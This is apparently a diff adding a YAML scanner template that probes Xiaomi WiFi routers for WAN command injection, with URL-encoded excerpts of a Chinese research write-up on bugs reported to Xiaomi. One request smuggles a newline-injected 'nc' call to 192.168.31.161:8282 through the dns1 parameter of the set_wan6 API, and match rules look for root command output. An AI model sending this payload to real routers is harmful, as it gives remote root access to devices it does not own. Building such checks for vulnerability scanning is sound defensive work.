@@ -1,0 +1,103 @@
+Id:
+VulnIde: 'vuln-Tss-19886'
+Name: '小米WiFi路由器漏洞挖掘-WAN 命令注入、LAN 认证后堆栈缓冲区溢出、LAN 身份验证命令注入、WAN 堆栈缓冲区溢出'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/luci/;stok=3ab3ea7324a1eb604be37dff197cf504/api/xqnetwork/set_wan6?wanType=native&dns1=anything%0anc%20192.168.31.161%208282'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/cgi-bin/luci/;stok={AUTH_TOKEN}/api/xqsmarthome/request_smartcontroller'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】小米WiFi路由器漏洞挖掘-WAN 命令注入、LAN 认证后堆栈缓冲区溢出、LAN 身份验证命令注入、WAN 堆栈缓冲区溢出
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E小米WiFi路由器漏洞挖掘-WAN 命令注入、LAN 认证后堆栈缓冲区溢出、LAN 身份验证命令注入、WAN 堆栈缓冲区溢出%3C/h1%3E
+  %3Cp%3EOts安全 2024-03-28 12:09%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845338972030.gif" alt="image"%3E%3C/p%3E
+  %3Cp%3E我们的研究重点是MI AIoT Router AC2350在 LAN 和 WAN 接口上获得远程代码执行。我们在路由器中发现了多个漏洞，允许攻击者获得路由器的 root 访问权限。我们向小米发送了 8 份关于他们的HackerOne 错误赏金计划的报告- 根据他们的说法，所有错误都应该在最新的固件更新中得到修复。%3C/p%3E
+  %3Cp%3EAobo Wang 和 Jihong Cheng之前在 Hitcon 2020 上的研究展示了小米路由器中的各种漏洞。然而，在分析过程中，MI AIoT Router AC2350,我们发现 Wang 和 Cheng 先前在 2020 年发现的某些错误仍然存在。看来这些漏洞在我们路由器的最新固件更新中尚未得到纠正，包括Global 3.0.36 和 China 1.3.8。它们仅在 CVE 描述中指定的路由器版本中得到修复，即。 因此Mi AIoT Router AX3600.，我们决定将这些重新发现的错误与我们的新错误一起通知小米。%3C/p%3E
+  %3Cp%3E%3Cstrong%3E环境%3C/strong%3E%3C/p%3E
+  %3Cp%3E小米销售多种基于OpenWrt的WiFi路由器。因此，Web功能是通过OpenWrt的luciLua包来提供的。幸运的是，与小米路由器的其他固件相比，包含Web功能的Lua脚本没有加密，使我们可以轻松分析代码并定位API函数。%3C/p%3E
+  %3Cp%3E所有二进制文件都执行为root，因此，任何允许在路由器上执行任意代码的漏洞都将导致访问root。这很有趣，因为即使是通过 Web 界面发现的命令注入也会导致对操作系统的最高级别访问。%3C/p%3E
+  %3Cp%3E与大多数 WiFi 路由器类似，路由器的 Web 界面上提供身份验证门户，并且不同的权限级别可保护对某些 API 功能的访问。在 Web 门户上进行身份验证后，会生成一个令牌并在 URL 中发送，以表明用户已通过身份验证。该授权令牌可以在 URL 参数中找到stok。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845339904792.png" alt="image"%3E%3C/p
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-52029）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=152029
+  https://github.com/gelusus/wxvl
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745845338972030.gif
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745845339904792.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745845339512388.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 小米WiFi路由器漏洞挖掘-WAN 命令注入、LAN 认证后堆栈缓冲区溢出、LAN 身份验证命令注入、WAN 堆栈缓冲区溢出
+    Description: |
+      【语料描述】小米WiFi路由器漏洞挖掘-WAN 命令注入、LAN 认证后堆栈缓冲区溢出、LAN 身份验证命令注入、WAN 堆栈缓冲区溢出
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E小米WiFi路由器漏洞挖掘-WAN 命令注入、LAN 认证后堆栈缓冲区溢出、LAN 身份验证命令注入、WAN 堆栈缓冲区溢出%3C/h1%3E
+      %3Cp%3EOts安全 2024-03-28 12:09%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845338972030.gif" alt="image"%3E%3C/p%3E
+      %3Cp%3E我们的研究重点是MI AIoT Router AC2350在 LAN 和 WAN 接口上获得远程代码执行。我们在路由器中发现了多个漏洞，允许攻击者获得路由器的 root 访问权限。我们向小米发送了 8 份关于他们的HackerOne 错误赏金计划的报告- 根据他们的说法，所有错误都应该在最新的固件更新中得到修复。%3C/p%3E
+      %3Cp%3EAobo Wang 和 Jihong Cheng之前在 Hitcon 2020 上的研究展示了小米路由器中的各种漏洞。然而，在分析过程中，MI AIoT Router AC2350,我们发现 Wang 和 Cheng 先前在 2020 年发现的某些错误仍然存在。看来这些漏洞在我们路由器的最新固件更新中尚未得到纠正，包括Global 3.0.36 和 China 1.3.8。它们仅在 CVE 描述中指定的路由器版本中得到修复，即。 因此Mi AIoT Router AX3600.，我们决定将这些重新发现的错误与我们的新错误一起通知小米。%3C/p%3E
+      %3Cp%3E%3Cstrong%3E环境%3C/strong%3E%3C/p%3E
+      %3Cp%3E小米销售多种基于OpenWrt的WiFi路由器。因此，Web功能是通过OpenWrt的luciLua包来提供的。幸运的是，与小米路由器的其他固件相比，包含Web功能的Lua脚本没有加密，使我们可以轻松分析代码并定位API函数。%3C/p%3E
+      %3Cp%3E所有二进制文件都执行为root，因此，任何允许在路由器上执行任意代码的漏洞都将导致访问root。这很有趣，因为即使是通过 Web 界面发现的命令注入也会导致对操作系统的最高级别访问。%3C/p%3E
+      %3Cp%3E与大多数 WiFi 路由器类似，路由器的 Web 界面上提供身份验证门户，并且不同的权限级别可保护对某些 API 功能的访问。在 Web 门户上进行身份验证后，会生成一个令牌并在 URL 中发送，以表明用户已通过身份验证。该授权令牌可以在 URL 参数中找到stok。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745845339904792.png" alt="image"%3E%3C/p
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-52029）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-52029)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-52029). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
